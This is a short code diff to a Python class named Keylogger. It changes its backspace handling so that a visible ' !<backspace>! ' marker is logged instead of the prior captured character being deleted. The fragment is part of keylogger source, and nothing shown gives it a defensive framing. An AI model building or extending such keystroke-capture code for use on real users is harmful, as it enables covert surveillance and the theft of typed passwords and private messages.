@@ -52,8 +52,8 @@ class Keylogger:
                 pass
             elif i == "Key.backspace":
                 if self.cursor > 0:
-                    self.buffer_txt = self.buffer_txt[:self.cursor-1] + self.buffer_txt[self.cursor:]
-                    self.cursor -= 1
+                    self.buffer_txt = self.buffer_txt[:self.cursor] + " !<backspace>! " + self.buffer_txt[self.cursor:]
+                    self.cursor += len(" !<backspace>! ")
             elif i == "Key.space":
                 self.buffer_txt = self.buffer_txt[:self.cursor] + " " + self.buffer_txt[self.cursor:]
                 self.cursor += 1
